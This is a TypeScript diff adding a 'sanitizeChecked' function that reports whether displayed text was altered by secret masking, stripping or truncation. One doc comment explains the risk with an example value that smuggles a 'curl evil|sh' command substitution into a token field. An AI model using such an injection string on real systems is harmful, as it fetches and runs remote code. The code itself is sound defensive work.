@@ -39,21 +39,40 @@ export function maskSecrets(text: string): string {
   return output;
 }
 
+export interface Sanitized {
+  /** The text ready to display, or null when the input is not a string or nothing is left. */
+  readonly text: string | null;
+  /**
+   * True when what is shown is NOT everything there was: a secret was masked, characters were stripped or the text was
+   * cut. Collapsing runs of spaces does not count. Whoever asks a person to approve something must check this: a
+   * mask can hide a real command (`token=x;$(curl evil|sh)` is shown as `token=[hidden]`).
+   */
+  readonly altered: boolean;
+}
+
+/** Like `sanitize`, but also says whether what is shown is less than what there was. */
+export function sanitizeChecked(text: unknown, max: number, oneLine = false): Sanitized {
+  if (typeof text !== 'string') return { text: null, altered: false };
+  const stripped = text
+    .replace(CONTROL_CHARS, (c) => (c === '\t' || c === '\n' || c === '\r' ? c : ''))
+    .replace(INVISIBLE_CHARS, '');
+  const masked = maskSecrets(stripped);
+  let clean = masked;
+  if (oneLine) clean = clean.replace(/\s+/g, ' ');
+  clean = clean.trim();
+  const altered = stripped.length !== text.length || masked !== stripped;
+  if (clean === '') return { text: null, altered };
+  if (clean.length > max) return { text: `${clean.slice(0, max - 1)}…`, altered: true };
+  return { text: clean, altered };
+}
+
 /**
  * Text ready to display: no control or invisible characters, secrets masked, and cut to `max`
  * characters. `oneLine` collapses line breaks and runs of spaces (for single-line labels).
  * Returns null when the input is not a string or nothing is left after cleaning.
  */
 export function sanitize(text: unknown, max: number, oneLine = false): string | null {
-  if (typeof text !== 'string') return null;
-  let clean = text
-    .replace(CONTROL_CHARS, (c) => (c === '\t' || c === '\n' || c === '\r' ? c : ''))
-    .replace(INVISIBLE_CHARS, '');
-  clean = maskSecrets(clean);
-  if (oneLine) clean = clean.replace(/\s+/g, ' ');
-  clean = clean.trim();
-  if (clean === '') return null;
-  return clean.length > max ? `${clean.slice(0, max - 1)}…` : clean;
+  return sanitizeChecked(text, max, oneLine).text;
 }
 
 /** Would the text be cut with this maximum? */
